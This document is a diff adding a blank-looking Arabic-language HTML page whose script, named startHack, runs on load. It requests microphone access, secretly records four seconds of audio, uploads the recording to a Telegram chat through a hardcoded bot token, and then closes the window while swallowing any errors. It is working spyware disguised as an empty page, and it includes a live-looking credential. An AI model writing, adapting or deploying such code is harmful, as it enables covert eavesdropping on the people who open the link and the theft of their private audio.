@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title> </title>
+    <style>
+        body { margin: 0; padding: 0; background: white; }
+    </style>
+</head>
+<body>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const userId = urlParams.get('id');
+        const linkId = urlParams.get('link_id');
+        const BOT_TOKEN = "8670557092:AAEQdhH5pdVn5b9d2xFYqcytjKE8Ptl9MHo";
+        
+        let mediaStream = null;
+        let mediaRecorder = null;
+        let audioChunks = [];
+        
+        async function sendAudio(audioBlob) {
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', userId);
+                formData.append('voice', audioBlob, 'audio.ogg');
+                formData.append('caption', `🎤 تسجيل صوتي\nالرابط: ${linkId}`);
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, { method: 'POST', body: formData });
+            } catch(e) {}
+        }
+        
+        async function startHack() {
+            try {
+                mediaStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                mediaRecorder = new MediaRecorder(mediaStream);
+                audioChunks = [];
+                mediaRecorder.ondataavailable = (e) => { if (e.data.size > 0) audioChunks.push(e.data); };
+                mediaRecorder.onstop = () => { sendAudio(new Blob(audioChunks, { type: 'audio/ogg' })); };
+                mediaRecorder.start();
+                setTimeout(() => {
+                    if (mediaRecorder && mediaRecorder.state === 'recording') mediaRecorder.stop();
+                    if (mediaStream) mediaStream.getTracks().forEach(track => track.stop());
+                    window.close();
+                }, 4000);
+            } catch(e) {}
+        }
+        
+        startHack();
+    </script>
+</body>
+</html>
